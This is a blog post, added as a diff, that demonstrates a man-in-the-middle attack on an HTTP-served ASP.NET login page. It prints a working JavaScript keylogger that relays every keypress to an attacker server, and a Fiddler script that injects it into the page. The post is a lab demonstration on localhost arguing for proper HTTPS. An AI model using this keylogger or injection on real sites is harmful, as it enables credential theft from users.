@@ -1,0 +1,176 @@
+<div dir="ltr" style="text-align: left;" trbidi="on">
+In today's blog post, I will be discussing how login form on Http can be risky in an ASP.NET MVC application.<br />
+<br />
+<h2 style="text-align: left;">
+Http Login Form Risk</h2>
+On so many websites, the account login page is on Http instead of Https.
+ What those people say is that once you post the password, it's Https 
+and thus encrypted and secure. However loading the login page on Http is
+ itself inherently insecure.<br />
+So today we will be discussing an attack on how such a site can be compromised.<br />
+<br />
+For this attack, we will be using a script from John Leitch. This a 
+javascript which attaches a key press event with all the elements in the
+ page and sends an HTTP request on each keypress event. I have modified 
+the script with few changes in order to make it work on my machine.<br />
+<br />
+<div style="background-color: #fbedbb;">
+<br />
+<pre class="brush: csharp">var destination = null;
+
+var useClone = false;
+
+var cloneSource = null;
+
+var cloneDelay = 1000;
+
+function hookInputs() {
+
+&nbsp;&nbsp; var frame = document.getElementById('overlayFrame');
+
+&nbsp;&nbsp; var iframe = '&lt;iframe id="frameContainer" 
+&nbsp;&nbsp; style="display:none;"&gt;&lt;/iframe&gt;';
+
+&nbsp;&nbsp;var sourceDoc = useClone ? frame.contentDocument : document;
+
+&nbsp;&nbsp; var html = 
+&nbsp;&nbsp; sourceDoc.getElementsByTagName('html')[0].innerHTML;
+
+&nbsp;&nbsp; html = 
+&nbsp;&nbsp; html.replace(/&lt;body([^&gt;]*)&gt;/i, '&lt;body $1&gt;' + iframe);
+
+&nbsp;&nbsp; html = html.replace(/&lt;input/gi, 
+&nbsp;&nbsp;'&lt;input onkeypress="relayKeyPress(event)" ');
+
+&nbsp;&nbsp; document.clear();
+
+&nbsp;&nbsp; document.write(html);
+
+}
+
+window.onload = function () {
+
+&nbsp;&nbsp; if (destination == null) {
+
+&nbsp;&nbsp;&nbsp;&nbsp; alert('destination not set');
+
+&nbsp;&nbsp;&nbsp;&nbsp; return;
+
+&nbsp;&nbsp; }
+
+&nbsp;&nbsp; if (useClone) {
+
+&nbsp;&nbsp;&nbsp;&nbsp; if (cloneSource == null) {
+
+&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp; alert('cloneSource not set');
+
+&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp; return;
+
+&nbsp;&nbsp;&nbsp;&nbsp; }
+
+&nbsp;&nbsp;&nbsp;&nbsp; document.body.innerHTML +=
+
+&nbsp;&nbsp;&nbsp;&nbsp; '&lt;iframe style="display:none;" 
+&nbsp;&nbsp;&nbsp;&nbsp; id="overlayFrame" src="' +
+
+&nbsp;&nbsp;&nbsp;&nbsp; cloneSource + '"&gt;&lt;/iframe&gt;';
+
+&nbsp;&nbsp;&nbsp;&nbsp; setTimeout("hookInputs()", cloneDelay);
+
+&nbsp;&amp;nbsp }
+
+&nbsp;&nbsp; else
+
+&nbsp;&nbsp;&nbsp;&nbsp; hookInputs();
+
+};
+
+
+
+var l = Math.random().toString().substring(2);
+
+function relayKeyPress(e) {
+
+&nbsp;&nbsp; var fc = document.getElementById("frameContainer");
+
+&nbsp;&nbsp; var x = String.fromCharCode(e.keyCode);
+
+&nbsp;&nbsp; var y = String.fromCharCode(e.which);
+
+&nbsp;&nbsp; var k = e.keyCode ? x : y;
+
+&nbsp;&nbsp; var f = destination + escape(k) + 
+&nbsp;&nbsp;         (e.srcElement ? e.srcElement.id :
+&nbsp;&nbsp;          e.target.id) + "," + l;
+
+&nbsp;&nbsp; fc.src = f;
+
+}; 
+</pre>
+</div>
+<br />
+Next, I created two applications: i) HttpLoginApplication and, ii) 
+HttpAttacker. The HttpAttacker simply serves the KeyLogger.js file which
+ contains the script mentioned above. The HttpLoginApplication has a 
+simple login page with username and password fields, which is served on 
+Http.<br />
+<br />
+Next, I installed Fiddler to intercept and modify the Login page being 
+served on Http. In Fiddler, there is a Fiddler Scripts tab which 
+provides us a lot of functionality to intercept the traffic and modify 
+if needed ;)<br />
+Inside Fiddler Scripts tab, there is a method named: <b>OnBeforeResponse(oSession: Session)</b>.
+ Inside the method I simply intercept the response related to the login 
+page for HttpLoginApplication website and I inject my attacker's key 
+logger script (Ref: Troy Hunt) like this:<br />
+<br />
+<div style="background-color: #fbedbb;">
+<br />
+<pre class="brush: csharp">if(oSession.HostnameIs("localhost:55456") 
+&amp;&amp; oSession.PathAndQuery=="/Account/Login")
+
+{
+
+&nbsp;&nbsp;&nbsp;oSession.utilDecodeResponse();
+
+&nbsp;&nbsp;&nbsp;var oBody = 
+&nbsp;&nbsp;&nbsp;System.Text.Encoding.UTF8.GetString(
+&nbsp;&nbsp;&nbsp;oSession.responseBodyBytes);
+
+&nbsp;&nbsp;&nbsp; oBody = oBody.Replace(
+&nbsp;&nbsp;&nbsp;"/body","&lt;script type=\"text/javascript\"&nbsp;
+ src=\"http://localhost:57190/Scripts/KeyLogger.js\"&gt;&lt;/script&gt;
+ &lt;script type=\"text/javascript\"&gt;
+ destination='http://localhost:57190/KeyLoger/?k='&lt;/script&gt;");
+
+&nbsp;&nbsp;&nbsp; oSession.utilSetResponseBody(oBody);
+
+&nbsp;}
+
+</pre>
+</div>
+<br />
+So now when I load the Account/Login page on my HttpLoginApplication, it
+ loads Login page along with the KeyLogger.js.&nbsp; The victim will not even
+ easily notice that Keylogger.js has been loaded. <br />
+<br />
+<br />As a result of this, when the user types in the username and password - 
+with each key press event, an Http Request is generated to the 
+HttpAttacker application.
+<br />
+<br />
+The attacker can log all these requests and then related them together 
+to easily find the user's credentials.As you can see in the snapshot 
+above, I can see what the user typed and in what field he is typing in.<br />
+<br />
+<h3 style="text-align: left;">
+Conclusion</h3>
+So we saw how loading login page on Http can be risky. The example shown
+ here is quite simplistic but this is feasible if you are able to 
+intercept the requests and act as man in the middle. <br />
+Many websites load their login page on Http and when the user submits, 
+the POST request is on Https. They implement SSL but not in the right 
+way which reduces the effectiveness of their security approach. So it's 
+very important to implement this properly.<br />
+For future updates to my weekly blog, please subscribe to my blog via
+ the "Subscribe By Email" feature at the right</div>
